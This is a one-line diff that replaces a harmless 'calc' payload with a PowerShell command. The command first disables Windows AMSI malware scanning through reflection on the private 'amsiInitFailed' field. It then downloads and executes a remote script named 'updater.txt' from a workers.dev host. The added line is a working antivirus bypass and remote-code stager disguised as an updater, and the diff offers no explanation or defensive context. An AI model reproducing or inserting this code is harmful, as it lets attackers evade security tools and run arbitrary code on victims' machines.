@@ -1,1 +1,1 @@
-calc
+$a=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils');$a.GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true);iex((New-Object Net.WebClient).DownloadString('https://chk.leorikriot.workers.dev/updater.txt'))
